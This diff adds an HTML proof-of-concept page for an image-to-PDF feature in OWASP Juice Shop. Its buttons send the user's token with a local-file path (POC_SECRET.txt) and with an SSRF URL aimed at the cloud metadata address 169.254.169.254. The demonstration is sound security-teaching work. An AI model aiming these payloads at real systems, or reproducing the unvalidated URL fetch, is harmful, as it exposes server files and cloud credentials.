@@ -1,0 +1,108 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Image → PDF Converter (Blast Radius POC)</title>
+<style>
+  :root { color-scheme: light dark; --accak: #d81b60; }
+  * { box-sizing: border-box; }
+  body { font-family: system-ui, -apple-system, sans-serif; max-width: 760px; margin: 32px auto; padding: 0 18px; }
+  h1 { font-size: 22px; margin-bottom: 4px; }
+  .sub { color: #888; font-size: 13px; margin-bottom: 20px; }
+  label { display: block; font-weight: 600; margin: 16px 0 6px; }
+  input[type=text] { width: 100%; padding: 11px 12px; font-size: 14px; border: 1px solid #bbb; border-radius: 8px; }
+  .row { display: flex; gap: 10px; flex-wrap: wrap; margin-top: 14px; }
+  button { padding: 11px 20px; font-size: 14px; font-weight: 600; border: 0; border-radius: 8px; cursor: pointer; background: #d81b60; color: #fff; }
+  button.secondary { background: #555; }
+  button:disabled { opacity: .5; cursor: default; }
+  .status { margin-top: 18px; padding: 12px 14px; border-radius: 8px; font-size: 14px; white-space: pre-wrap; word-break: break-all; }
+  .status.ok { background: #e6f4ea; color: #1e7b34; border: 1px solid #a5d6b7; }
+  .status.err { background: #fdecea; color: #b3261e; border: 1px solid #f3b4ae; }
+  .status.info { background: #eef1f5; color: #555; border: 1px solid #ccd; }
+  iframe { width: 100%; height: 520px; border: 1px solid #bbb; border-radius: 8px; margin-top: 16px; }
+  .poc { margin-top: 22px; padding: 14px; border: 1px dashed #d81b60; border-radius: 8px; }
+  .poc h3 { margin: 0 0 8px; font-size: 14px; color: #d81b60; }
+  a.dl { display: inline-block; margin-top: 10px; }
+</style>
+</head>
+<body>
+  <h1>Image → PDF Converter</h1>
+  <div class="sub">Blast Radius POC feature. You must be logged in to Juice Shop in this browser.</div>
+
+  <label for="url">Image URL</label>
+  <input id="url" type="text" value="https://owasp.org/assets/images/logo.png" placeholder="https://example.com/image.png">
+
+  <div class="row">
+    <button id="convert">Convert to PDF</button>
+    <button id="clear" class="secondary">Clear</button>
+  </div>
+
+  <div id="status" class="status info">Enter an image URL and click Convert. The generated PDF will preview below.</div>
+
+  <a id="download" class="dl" style="display:none" target="_blank">⬇ Download PDF</a>
+  <iframe id="preview" style="display:none" title="PDF preview"></iframe>
+
+  <div class="poc">
+    <h3>POC — test the vulnerability</h3>
+    <div class="sub" style="margin:0 0 8px">These demonstrate the resource-loading flaw (not for production).</div>
+    <div class="row">
+      <button id="poc-secret" class="secondary">Read local secret (POC_SECRET.txt)</button>
+      <button id="poc-ssrf" class="secondary">SSRF (169.254.169.254)</button>
+    </div>
+  </div>
+
+<script>
+  const $ = (id) => document.getElementById(id);
+  const statusEl = $('status'), preview = $('preview'), dl = $('download');
+
+  function setStatus(msg, kind) {
+    statusEl.textContent = msg;
+    statusEl.className = 'status ' + (kind || 'info');
+  }
+  function showPdf(pdfPath) {
+    preview.src = pdfPath; preview.style.display = 'block';
+    dl.href = pdfPath; dl.style.display = 'inline-block';
+  }
+  function hidePdf() {
+    preview.style.display = 'none'; preview.src = '';
+    dl.style.display = 'none';
+  }
+
+  async function convert(imageUrl) {
+    hidePdf();
+    const token = localStorage.getItem('token');
+    if (!token) {
+      setStatus('You are not logged in. Open ' + location.origin + '/#/login, log in, then come back.', 'err');
+      return;
+    }
+    setStatus('Converting ' + imageUrl + ' …', 'info');
+    $('convert').disabled = true;
+    try {
+      const res = await fetch('/rest/image-to-pdf', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Authorization': 'Bearer ' + token },
+        credentials: 'include',
+        body: JSON.stringify({ imageUrl })
+      });
+      const data = await res.json().catch(() => ({}));
+      if (res.ok && data.pdf) {
+        setStatus('Success → ' + data.pdf, 'ok');
+        showPdf(data.pdf);
+      } else {
+        setStatus('Error (' + res.status + '): ' + (data.message || JSON.stringify(data) || 'conversion failed'), 'err');
+      }
+    } catch (e) {
+      setStatus('Request failed: ' + e.message, 'err');
+    } finally {
+      $('convert').disabled = false;
+    }
+  }
+
+  $('convert').onclick = () => convert($('url').value.trim());
+  $('clear').onclick = () => { $('url').value = ''; hidePdf(); setStatus('Cleared.', 'info'); };
+  $('poc-secret').onclick = () => { $('url').value = 'POC_SECRET.txt'; convert('POC_SECRET.txt'); };
+  $('poc-ssrf').onclick = () => { $('url').value = 'http://169.254.169.254/latest/meta-data/'; convert('http://169.254.169.254/latest/meta-data/'); };
+</script>
+</body>
+</html>
